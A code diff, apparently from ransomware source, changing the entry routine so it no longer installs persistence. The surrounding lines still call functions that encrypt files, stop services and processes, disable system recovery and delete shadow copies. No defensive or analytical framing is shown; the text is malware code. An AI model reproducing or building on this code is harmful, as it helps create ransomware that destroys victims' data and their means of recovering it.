@@ -861,7 +861,7 @@ void entry() {
             QueryPerformanceCounter((LARGE_INTEGER*)&g_t0);
         }
 
-        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } if (!argz_option(argc, argv, L"nopersist")) _install_persistence(); _stop_services(); _kill_recovery();
+        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services(); _kill_recovery();
         _stop_processes();
         _remove_shadows();
 
